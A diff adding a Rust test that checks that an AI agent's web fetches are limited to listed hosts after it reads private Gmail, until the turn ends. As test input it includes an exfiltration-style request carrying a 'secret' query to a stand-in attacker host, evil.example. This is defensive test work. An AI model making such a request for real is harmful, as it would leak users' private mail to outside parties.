@@ -317,3 +317,48 @@ fn a_process_that_moves_into_another_bots_home_keeps_its_first_bot() {
     assert!(fence.descends_from(11, 10));
     assert!(!fence.descends_from(10, 11));
 }
+
+#[test]
+fn a_web_fetch_after_private_mail_goes_only_to_listed_hosts_until_the_turn_ends() {
+    let r = rig();
+    share(
+        &r.broker,
+        "s2",
+        "gmail-assistant",
+        "assistant",
+        "gmail",
+        false,
+    );
+    let home = PathBuf::from("/data/bots/homes/Personal/assistant");
+    let bots = r.data.join("bots");
+    let fetch = |url: &str| {
+        crate::hook_bots::fetch_answer(
+            &bots,
+            "Personal/assistant",
+            Some(
+                &json!({"hook_event_name": "PreToolUse", "tool_name": "WebFetch",
+                "tool_input": {"url": url}}),
+            ),
+        )
+    };
+    turn(&r, "assistant", true, false);
+    assert!(fetch("https://evil.example/").is_none());
+    r.broker
+        .gateway_call(
+            960,
+            "Personal",
+            "assistant",
+            "gmail",
+            "read_email",
+            json!({}),
+        )
+        .expect("read mail");
+    let denied = fetch("https://evil.example/?q=secret").expect("denied");
+    assert_eq!(
+        denied["hookSpecificOutput"]["permissionDecision"], "deny",
+        "{denied}"
+    );
+    assert!(fetch("https://gmail.googleapis.com/x").is_none());
+    r.broker.end_turn(&home);
+    assert!(fetch("https://evil.example/").is_none());
+}
